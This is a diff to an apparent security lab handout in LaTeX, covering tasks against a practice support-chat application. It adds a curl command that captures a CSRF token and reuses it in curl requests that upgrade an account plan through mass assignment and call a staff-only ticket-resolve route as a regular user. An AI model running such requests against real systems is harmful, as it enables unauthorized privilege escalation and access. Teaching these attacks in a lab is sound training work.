@@ -91,9 +91,15 @@ your account tier and run a staff function you should never reach:
 \end{enumerate}
 
 Tasks 1--3 are in the \textbf{chat} (8080); Tasks 4--5 are from \textbf{Kali}
-(\cmd{curl}). Sign in as \cmd{alice}; keep one cookie jar \cmd{jar}. The two POSTs in
-Tasks 4--5 need your CSRF token (read it as in earlier exercises). Replace
-\cmd{<ip>:<port>} and \cmd{<token>}.
+(\cmd{curl}). Sign in as \cmd{alice} and keep one cookie jar \cmd{jar}. The POSTs in
+Tasks 4--5 need your CSRF token --- read it once into \cmd{\$tok}:
+
+\begin{shbox}
+tok=$(curl -s -b jar http://<ip>:<port>/support/dashboard \
+      | grep -oP '(?<=name="csrf" content=")[^"]+')
+\end{shbox}
+
+Replace \cmd{<ip>:<port>} with your target; use \cmd{\$tok} in the commands below.
 
 % ---------------- Q32 ----------------
 \section{Claim an action that never happened (flag)}
@@ -173,7 +179,7 @@ not control:
 
 \begin{shbox}
 curl -s -b jar -X POST http://<ip>:<port>/support/api/profile \
-  -H "X-CSRF-Token: <token>" -H "Content-Type: application/json" \
+  -H "X-CSRF-Token: $tok" -H "Content-Type: application/json" \
   -d '{"company":"Werkblick Software","plan":"enterprise"}' | jq
 \end{shbox}
 
@@ -197,7 +203,7 @@ Call the staff resolve route on any ticket (it lives under \cmd{/staff/}):
 \begin{shbox}
 curl -s -b jar -X POST \
   http://<ip>:<port>/support/api/staff/tickets/7/resolve \
-  -H "X-CSRF-Token: <token>" | jq
+  -H "X-CSRF-Token: $tok" | jq
 \end{shbox}
 
 \expected{The staff function runs for you --- the ticket's status becomes
